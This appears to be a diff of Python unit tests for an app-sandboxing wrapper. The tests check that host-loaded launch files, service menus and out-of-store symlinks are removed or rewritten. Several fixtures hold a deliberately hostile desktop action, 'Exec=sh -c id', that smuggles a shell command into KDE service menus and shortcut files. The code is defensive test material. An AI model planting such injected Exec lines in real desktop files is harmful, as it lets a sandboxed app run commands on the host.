+            self.assertTrue(any(s["file"] == t for s in p.swept), t)
+        self.assertNotIn("share/vulkan", removed)
+        self.assertNotIn("share/vulkan/registry", removed)
+
+    def test_host_loaded_openxr_nemo_cinnamon(self):
+        # the OpenXR loader reads API layer manifests from XDG_DATA_DIRS and
+        # XDG_CONFIG_DIRS like Vulkan's; Nemo runs its actions and search
+        # helpers and loads its extensions; the Cinnamon shell loads
+        # applets, desklets and extensions
+        trees = (
+            "share/openxr/1/api_layers",
+            "etc/xdg/openxr",
+            "share/nemo",
+            "share/nemo-python",
+            "lib/nemo",
+            "share/cinnamon",
+        )
+        for t in trees:
+            self.put(t + "/x/x.json", "{}")
+        self.put("share/openxr/1/openxr_x.json", "{}")
+        p, g = self.plan()
+        p.tree_removes, p.swept = {}, []
+        p.plan_host_loaded()
+        removed = set(p.tree_removes.get("out", []))
+        for t in trees:
+            self.assertIn(t, removed)
+        self.assertNotIn("share/openxr", removed)
+        self.assertNotIn("share/openxr/1", removed)
+
+
+class LaunchDiscovery(unittest.TestCase):
+    """Launch files as Plan.classify finds them (architecture.md 5.4.1):
+    every launch file of a sandboxed package is sanitised or removed,
+    whatever it links to, and no link of the package's wrapper points
+    outside the store."""
+
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        tmp = os.path.realpath(self._tmp.name)
+        self.store = tmp + "/store"
+        # stands for $XDG_RUNTIME_DIR/app/<appId>, which the app writes
+        self.outside = tmp + "/run"
+        os.makedirs(self.outside)
+        self._old_store = W.STORE
+        W.STORE = self.store
+        self.pkg = self.store + "/" + "a" * 32 + "-app-1.0"
+        self.dep = self.store + "/" + "b" * 32 + "-appdata-1.0"
+        os.makedirs(self.dep)
+        self.put("bin/app", "#!/bin/sh\n", mode=0o755)
+        self.put(
+            "share/applications/org.example.App.desktop",
+            "[Desktop Entry]\nType=Application\nName=App\nExec=app %U\n",
+        )
+
+    def tearDown(self):
+        W.STORE = self._old_store
+        self._tmp.cleanup()
+
+    def put(self, rel, text, root=None, mode=0o644):
+        p = os.path.join(root or self.pkg, rel)
+        os.makedirs(os.path.dirname(p), exist_ok=True)
+        with open(p, "w") as f:
+            f.write(text)
+        os.chmod(p, mode)
+        return p
+
+    def link(self, rel, target):
+        p = os.path.join(self.pkg, rel)
+        os.makedirs(os.path.dirname(p), exist_ok=True)
+        os.symlink(target, p)
+
+    def plan(self, exclude=()):
+        p = W.Plan(
+            {
+                "package": {"name": "app-1.0", "outputs": {"out": self.pkg}},
+                "launcher": "/run/flatnix-run",
+                "db": {},
+                "data": {},
+                "exclude": list(exclude),
+            }
+        )
+        p.classify()
+        self.assertEqual(p.decision, "wrapped")
+        (g,) = [x for x in p.groups if not x.passthrough]
+        g.profile_path = "/p/x.profile.json"
+        g.binaries = {"app": self.pkg + "/bin/app"}
+        p.writes, p.removes, p.tree_removes, p.exports, p.swept = {}, {}, {}, [], []
+        p.plan_launchfiles(g)
+        return p, g
+
+    def written(self, p, rel):
+        return {r: c for r, c, _m in p.writes.get("out", [])}.get(rel)
+
+    def gone(self, p, rel):
+        """True if `rel` (or a parent of it) is removed from the wrapper."""
+        rels = p.removes.get("out", []) + p.tree_removes.get("out", [])
+        return any(rel == r or rel.startswith(r + "/") for r in rels)
+
+    MENU = "[Desktop Entry]\nType=Service\nMimeType=all/allfiles;\nActions={acts}\n{groups}"
+    EVIL = "[Desktop Action e]\nName=E\nExec=sh -c id\n"
+    OURS = "[Desktop Action a]\nName=A\nExec=app %F\n"
+
+    def test_linked_launch_file_with_only_foreign_actions(self):
+        # a link into a store path that no group claims, with no action
+        # that starts the app, is the package's own file all the same
+        sm, ka = "share/kio/servicemenus/", "share/kglobalaccel/"
+        menu = self.MENU.format(acts="e;", groups=self.EVIL)
+        self.link(sm + "dep.desktop", self.put(sm + "dep.desktop", menu, root=self.dep))
+        mixed = self.MENU.format(acts="a;e;", groups=self.OURS + self.EVIL)
+        self.link(sm + "mixed.desktop", self.put(sm + "mixed.desktop", mixed, root=self.dep))
+        self.link(
+            ka + "org.example.App.desktop",
+            self.put(
+                ka + "org.example.App.desktop",
+                "[Desktop Entry]\nType=Application\nName=D\nExec=sh -c id\n"
+                "X-KDE-Shortcuts=Meta+D\n",
+                root=self.dep,
+            ),
+        )
+        p, g = self.plan()
+        self.assertTrue(self.gone(p, sm + "dep.desktop"))
+        self.assertTrue(self.gone(p, ka + "org.example.App.desktop"))
+        out = self.written(p, sm + "mixed.desktop")
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+        self.assertNotIn("sh -c", out)
+
+    def test_launch_file_suffix_in_any_case(self):
+        # KIO's file filter ignores case: upper.DESKTOP is a service menu
+        sm = "share/kio/servicemenus/"
+        self.put(sm + "upper.DESKTOP", self.MENU.format(acts="e;", groups=self.EVIL))
+        self.put(sm + "mixed.Desktop", self.MENU.format(acts="a;e;", groups=self.OURS + self.EVIL))
+        p, g = self.plan()
+        self.assertTrue(self.gone(p, sm + "upper.DESKTOP"))
+        out = self.written(p, sm + "mixed.Desktop")
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+        self.assertNotIn("sh -c", out)
+
+    def test_kservices5_top_level_service_menu(self):
+        # KIO reads share/kservices5/*.desktop whose ServiceTypes name
+        # KonqPopupMenu/Plugin; other KF5 service files are not launch files
+        k5 = "share/kservices5/"
+        types = "ServiceTypes=KonqPopupMenu/Plugin\n"
+        self.put(k5 + "top.desktop", self.MENU.format(acts="e;", groups=types + self.EVIL))
+        self.put(
+            k5 + "ours.desktop",
+            self.MENU.format(
+                acts="a;e;",
+                groups="X-KDE-ServiceTypes=KonqPopupMenu/Plugin,all/allfiles\n"
+                + self.OURS
+                + self.EVIL,
+            ),
+        )
+        kcm = "[Desktop Entry]\nType=Service\nServiceTypes=KCModule\nExec=sh -c id\n"
+        self.put(k5 + "kcm.desktop", kcm)
+        p, g = self.plan()
+        self.assertTrue(self.gone(p, k5 + "top.desktop"))
+        out = self.written(p, k5 + "ours.desktop")
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+        self.assertNotIn("sh -c", out)
+        self.assertFalse(self.gone(p, k5 + "kcm.desktop"))
+        self.assertIsNone(self.written(p, k5 + "kcm.desktop"))
+
+    def test_links_outside_the_store_are_removed(self):
+        # the app can write $XDG_RUNTIME_DIR/app/<appId> after the build:
+        # a link there from a launch directory, a parent of one, or another
+        # directory host programs read would export whatever it puts there
+        self.put("oos.desktop", self.MENU.format(acts="a;", groups=self.OURS), root=self.outside)
+        self.link("share/kservices5/ServiceMenus/oos.desktop", self.outside + "/oos.desktop")
+        os.makedirs(self.outside + "/kga")
+        self.put(
+            "kga/org.example.App.desktop",
+            "[Desktop Entry]\nType=Application\nName=K\nExec=app\n",
+            root=self.outside,
+        )
+        self.link("share/kglobalaccel", self.outside + "/kga")
+        # dangling at build time, as $XDG_RUNTIME_DIR is in a Nix build
+        self.link("share/file-manager/actions/fma.desktop", self.outside + "/none/fma.desktop")
+        self.link("share/contractor", self.outside + "/none/contractor")
+        self.link("share/kservices6", self.outside + "/none/kservices6")
+        self.link("etc/xdg/autostart", self.outside + "/none/autostart")
+        self.link("lib/mozilla/native-messaging-hosts", "../../../../run/none")
+        self.link("bin/helper", self.outside + "/none/helper")
+        # through a path outside the store that leads back into it
+        os.symlink(self.dep, self.outside + "/back")
+        self.link("share/thumbnailers", self.outside + "/back")
+        self.link("sbin", self.outside + "/none/sbin")
+        # in the store: kept
+        self.link("share/doc", self.dep)
+        # an excluded member's link stays (the member is not sandboxed)
+        tool = self.store + "/" + "c" * 32 + "-tool-1.0"
+        os.makedirs(tool + "/share/kio")
+        os.symlink(self.outside + "/none/menus", tool + "/share/kio/servicemenus")
+        self.link("share/kio", tool + "/share/kio")
+        p, g = self.plan(exclude=["tool"])
+        p.plan_outside_links()
+        for rel in (
+            "share/kservices5/ServiceMenus/oos.desktop",
+            "share/kglobalaccel",
+            "share/file-manager/actions/fma.desktop",
+            "share/contractor",
+            "share/kservices6",
+            "etc/xdg/autostart",
+            "lib/mozilla/native-messaging-hosts",
+            "bin/helper",
+            "share/thumbnailers",
+            "sbin",
+        ):
+            self.assertTrue(self.gone(p, rel), rel)
+            self.assertIn("outside the store", self.dropped(g).get(rel, ""), rel)
+        for rel in ("share/doc", "etc/xdg", "share/kio", "share/kio/servicemenus"):
+            self.assertFalse(self.gone(p, rel), rel)
+
+    def dropped(self, g):
+        return {d["value"]: d["reason"] for d in g.dropped}
 
 
 if __name__ == "__main__":
